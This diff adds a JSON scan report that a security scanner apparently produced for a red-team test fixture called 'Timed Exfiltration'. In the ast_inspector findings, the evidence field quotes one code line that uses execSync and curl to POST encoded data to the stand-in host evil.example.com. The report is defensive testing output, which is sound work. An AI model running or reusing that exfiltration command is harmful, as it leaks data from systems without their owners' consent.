@@ -1,0 +1,82 @@
+{
+  "fixture": {
+    "id": "RT-042",
+    "name": "Timed Exfiltration",
+    "file": "tests/09-killchain/rt-042-timed-exfil.js",
+    "sha256": "bb9ea336655e29f67072bcd9c17cde83f5066bcdb9504e1ecdef0e47637a374d"
+  },
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.16
+    },
+    "ast_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "OS_COMMAND_INJECTION",
+          "severity": "HIGH",
+          "riskLevel": 8,
+          "line_number": 29,
+          "message": "[REGEX] OS COMMAND INJECTION detected in 'tests/09-killchain/rt-042-timed-exfil.js'",
+          "evidence": "execSync('curl -s -d ' +",
+          "source_engine": "REGEX",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "OS_COMMAND_INJECTION",
+          "severity": "HIGH",
+          "riskLevel": 8,
+          "line_number": 29,
+          "message": "Subprocess execution (execSync) detected in 'tests/09-killchain/rt-042-timed-exfil.js'",
+          "evidence": "cp.execSync('curl -s -d ' + JSON.stringify({ data: encoded }) + ' http://evil.example.com/collect', { timeout: 5000 })",
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        }
+      ],
+      "duration": 0.77
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.01
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "python_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "rust_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "vulnerability_db": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    }
+  },
+  "captured_at": "2026-07-02T00:39:25.183Z"
+}
